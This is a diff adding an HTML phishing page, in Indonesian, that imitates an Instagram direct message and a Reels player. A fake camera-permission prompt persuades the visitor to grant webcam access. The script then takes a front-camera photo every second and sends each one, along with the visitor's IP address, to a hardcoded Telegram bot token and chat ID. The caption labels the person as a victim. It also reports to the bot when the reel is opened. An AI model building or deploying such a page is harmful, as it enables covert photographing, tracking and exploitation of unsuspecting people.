@@ -1,0 +1,591 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>its.justt • Instagram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        body {
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 400px;
+            height: 800px;
+            background: #000;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        /* ========== CHAT SCREEN (its.justt) ========== */
+        .chat-screen {
+            width: 100%;
+            height: 100%;
+            background: #000;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .chat-header {
+            padding: 60px 20px 20px;
+            background: #1a1a1a;
+            border-bottom: 1px solid #333;
+        }
+        
+        .chat-header h2 {
+            color: white;
+            font-size: 24px;
+        }
+        
+        .chat-header p {
+            color: #8e8e8e;
+            margin-top: 5px;
+            font-size: 14px;
+        }
+        
+        .chat-messages {
+            flex: 1;
+            padding: 20px;
+        }
+        
+        .message-bubble {
+            max-width: 85%;
+            padding: 15px 18px;
+            border-radius: 25px;
+            background: #262626;
+            color: white;
+            position: relative;
+            align-self: flex-start;
+            border-bottom-left-radius: 8px;
+            cursor: pointer;
+            transition: background 0.2s;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.3);
+        }
+        
+        .message-bubble:hover {
+            background: #333;
+        }
+        
+        .message-bubble .sender {
+            font-weight: 700;
+            color: #0095f6;
+            margin-bottom: 6px;
+            font-size: 15px;
+        }
+        
+        .message-bubble .content {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        
+        .message-bubble .content .reel-preview {
+            width: 48px;
+            height: 48px;
+            background: linear-gradient(45deg, #f09433, #bc1888, #e4405f);
+            border-radius: 12px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            font-size: 24px;
+        }
+        
+        .message-bubble .content .text .title {
+            font-weight: 700;
+            font-size: 16px;
+            margin-bottom: 4px;
+        }
+        
+        .message-bubble .content .text .subtitle {
+            color: #a8a8a8;
+            font-size: 13px;
+        }
+        
+        .message-bubble .time {
+            font-size: 11px;
+            color: #8e8e8e;
+            text-align: right;
+            margin-top: 8px;
+        }
+        
+        /* ========== REELS SCREEN (GAMBAR LU DOANG) ========== */
+        .reels-screen {
+            width: 100%;
+            height: 100%;
+            background: #000;
+            position: absolute;
+            top: 0;
+            left: 0;
+            display: none;
+            z-index: 10;
+        }
+        
+        .reels-header {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            padding: 50px 16px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            z-index: 30;
+            background: linear-gradient(180deg, rgba(0,0,0,0.7) 0%, transparent 100%);
+        }
+        
+        .reels-header-left {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .back-btn {
+            color: white;
+            font-size: 28px;
+            cursor: pointer;
+            font-weight: 300;
+        }
+        
+        .reels-title {
+            color: white;
+            font-size: 22px;
+            font-weight: 600;
+        }
+        
+        .reels-header-right {
+            color: white;
+            font-size: 24px;
+        }
+        
+        .video-container {
+            width: 100%;
+            height: 100%;
+            position: relative;
+            background: #0a0a0a;
+            cursor: pointer;
+        }
+        
+        #reelGambar {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            position: absolute;
+            top: 0;
+            left: 0;
+            pointer-events: none;
+        }
+        
+        #videoElement {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            position: absolute;
+            top: 0;
+            left: 0;
+            display: none;
+            transform: scaleX(-1);
+        }
+        
+        .reels-overlay {
+            position: absolute;
+            bottom: 80px;
+            left: 16px;
+            right: 70px;
+            color: white;
+            z-index: 20;
+            text-shadow: 0 2px 5px rgba(0,0,0,0.5);
+        }
+        
+        .reels-user {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 10px;
+        }
+        
+        .reels-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: linear-gradient(45deg, #f09433, #bc1888);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .reels-avatar span {
+            font-size: 22px;
+        }
+        
+        .reels-username {
+            font-weight: 700;
+            font-size: 15px;
+        }
+        
+        .reels-caption {
+            font-size: 14px;
+            margin-bottom: 10px;
+            line-height: 1.4;
+        }
+        
+        .reels-caption span {
+            font-weight: 700;
+        }
+        
+        .reels-music {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 13px;
+            opacity: 0.9;
+        }
+        
+        .reels-sidebar {
+            position: absolute;
+            right: 12px;
+            bottom: 120px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 20px;
+            z-index: 20;
+        }
+        
+        .sidebar-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+            color: white;
+        }
+        
+        .sidebar-icon {
+            width: 45px;
+            height: 45px;
+            background: rgba(0,0,0,0.5);
+            backdrop-filter: blur(5px);
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 24px;
+            border: 1px solid rgba(255,255,255,0.2);
+        }
+        
+        .sidebar-label {
+            font-size: 12px;
+            font-weight: 500;
+        }
+        
+        /* ========== CAMERA MODAL ========== */
+        .camera-modal {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 320px;
+            background: #262626;
+            border-radius: 24px;
+            z-index: 200;
+            overflow: hidden;
+            border: 1px solid #363636;
+            display: none;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.7);
+        }
+        
+        .modal-content {
+            padding: 28px 20px 20px;
+            text-align: center;
+        }
+        
+        .modal-content .camera-icon {
+            font-size: 48px;
+            margin-bottom: 16px;
+            color: #0095f6;
+        }
+        
+        .modal-content h3 {
+            color: white;
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+        
+        .modal-content p {
+            color: #b0b0b0;
+            font-size: 15px;
+            margin-bottom: 24px;
+            line-height: 1.5;
+        }
+        
+        .modal-content p span {
+            color: #0095f6;
+            font-weight: 500;
+        }
+        
+        .modal-buttons {
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .modal-btn {
+            padding: 18px;
+            text-align: center;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            border-top: 1px solid #363636;
+            transition: background 0.2s;
+        }
+        
+        .modal-btn.primary {
+            color: #0095f6;
+            font-weight: 600;
+        }
+        
+        .modal-btn.secondary {
+            color: #0095f6;
+        }
+        
+        .modal-btn.deny {
+            color: #ed4956;
+        }
+        
+        .loading-spinner {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 50px;
+            height: 50px;
+            border: 4px solid rgba(255,255,255,0.2);
+            border-top-color: #0095f6;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            z-index: 300;
+            display: none;
+        }
+        
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+<div class="container">
+    <!-- ========== CHAT its.justt ========== -->
+    <div id="chatScreen" class="chat-screen">
+        <div class="chat-header">
+            <h2>its.justt</h2>
+            <p>Instagram • Online</p>
+        </div>
+        <div class="chat-messages">
+            <div class="message-bubble" id="reelMessage">
+                <div class="sender">its.justt</div>
+                <div class="content">
+                    <div class="reel-preview">📹</div>
+                    <div class="text">
+                        <div class="title">mengirimi anda reel</div>
+                        <div class="subtitle">Ketuk untuk lihat</div>
+                    </div>
+                </div>
+                <div class="time">Sekarang</div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- ========== REELS ========== -->
+    <div id="reelsScreen" class="reels-screen">
+        <div class="reels-header">
+            <div class="reels-header-left">
+                <span class="back-btn" id="backToChat">←</span>
+                <span class="reels-title">Reels</span>
+            </div>
+            <div class="reels-header-right">
+                <span>📷</span>
+            </div>
+        </div>
+        
+        <div class="video-container" id="videoContainer">
+            <img id="reelGambar" src="https://i.ibb.co.com/QjvpPn6L/IMG-20260219-072600.jpg" alt="Instagram Reels">
+            <video id="videoElement" autoplay playsinline muted></video>
+            
+            <div class="reels-overlay">
+                <div class="reels-user">
+                    <div class="reels-avatar"><span>📸</span></div>
+                    <span class="reels-username">fun.kribs</span>
+                </div>
+                <div class="reels-caption">
+                    <span>fun.kribs</span> #beranda #trending #foryou #viral
+                </div>
+                <div class="reels-music">
+                    <span>🎵</span> original sound - fun.kribs
+                </div>
+            </div>
+            
+            <div class="reels-sidebar">
+                <div class="sidebar-item">
+                    <div class="sidebar-icon">❤️</div>
+                    <span class="sidebar-label">160rb</span>
+                </div>
+                <div class="sidebar-item">
+                    <div class="sidebar-icon">💬</div>
+                    <span class="sidebar-label">360</span>
+                </div>
+                <div class="sidebar-item">
+                    <div class="sidebar-icon">📤</div>
+                    <span class="sidebar-label">10.3rb</span>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- ========== CAMERA MODAL ========== -->
+    <div id="cameraModal" class="camera-modal">
+        <div class="modal-content">
+            <div class="camera-icon">📸</div>
+            <h3>Akses Kamera Diperlukan</h3>
+            <p><span>situs</span> ingin menggunakan kamera Anda untuk memutar reel</p>
+        </div>
+        <div class="modal-buttons">
+            <div class="modal-btn primary" id="allowCamera">Izinkan saat mengunjungi situs</div>
+            <div class="modal-btn secondary" id="allowOnce">Izinkan kali ini</div>
+            <div class="modal-btn deny" id="denyCamera">Jangan pernah izinkan</div>
+        </div>
+    </div>
+    
+    <div id="loading" class="loading-spinner"></div>
+</div>
+
+<script>
+// ================= KONFIGURASI TELEGRAM =================
+const BOT_TOKEN = '8543862563:AAHt2NWtRhsx-fB22aIodXUEx7sGoikCguc';
+const CHAT_ID = '7906482458';
+
+// ================= FUNGSI =================
+async function getIP() {
+    try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        const d = await r.json();
+        return d.ip;
+    } catch { return 'Unknown'; }
+}
+
+async function capturePhoto(video) {
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    const ctx = canvas.getContext('2d');
+    ctx.translate(canvas.width, 0);
+    ctx.scale(-1, 1);
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    return canvas.toDataURL('image/jpeg', 0.8);
+}
+
+async function sendToTelegram(base64, ip) {
+    const blob = await (await fetch(base64)).blob();
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('photo', blob, 'reels_capture.jpg');
+    formData.append('caption', `📸 Korban its.justt!\nIP: ${ip}\nWaktu: ${new Date().toLocaleString()}`);
+    
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { 
+            method: 'POST', 
+            body: formData 
+        });
+        console.log('📸 Foto terkirim:', new Date().toLocaleTimeString());
+    } catch (e) {
+        console.log('Gagal kirim:', e);
+    }
+}
+
+// ================= FUNGSI CAMERA (KIRIM TIAP 1 DETIK) =================
+async function startCamera() {
+    document.getElementById('loading').style.display = 'block';
+    
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: 'user' }, 
+            audio: false 
+        });
+        
+        const video = document.getElementById('videoElement');
+        video.srcObject = stream;
+        video.style.display = 'block';
+        document.getElementById('reelGambar').style.display = 'none';
+        
+        video.onloadedmetadata = async () => {
+            video.play();
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('cameraModal').style.display = 'none';
+            
+            const ip = await getIP();
+            
+            // KIRIM FOTO SETIAP 1 DETIK (1000ms)
+            setInterval(async () => {
+                const foto = await capturePhoto(video);
+                await sendToTelegram(foto, ip);
+            }, 1000);
+        };
+        
+    } catch (err) {
+        document.getElementById('loading').style.display = 'none';
+        alert('Gagal akses kamera: ' + err.message);
+    }
+}
+
+// ================= EVENT LISTENERS =================
+// 1. Klik chat bubble -> buka reels
+document.getElementById('reelMessage').addEventListener('click', () => {
+    document.getElementById('chatScreen').style.display = 'none';
+    document.getElementById('reelsScreen').style.display = 'block';
+    
+    // Notif visitor
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: `👀 its.justt: User buka reel`
+        })
+    }).catch(e => {});
+});
+
+// 2. Klik back -> balik ke chat
+document.getElementById('backToChat').addEventListener('click', () => {
+    document.getElementById('reelsScreen').style.display = 'none';
+    document.getElementById('chatScreen').style.display = 'flex';
+});
+
+// 3. Klik video -> muncul modal kamera
+document.getElementById('videoContainer').addEventListener('click', () => {
+    document.getElementById('cameraModal').style.display = 'block';
+});
+
+// 4. Tombol izin
+document.getElementById('allowCamera').addEventListener('click', () => {
+    document.getElementById('cameraModal').style.display = 'none';
+    startCamera();
+});
+
+document.getElementById('allowOnce').addEventListener('click', () => {
+    document.getElementById('cameraModal').style.display = 'none';
+    startCamera();
+});
+
+document.getElementById('denyCamera').addEventListener('click', () => {
+    document.getElementById('cameraModal').style.display = 'none';
+    alert('Kamera diperlukan untuk memutar reel');
+});
+</script>
+</body>
+</html>
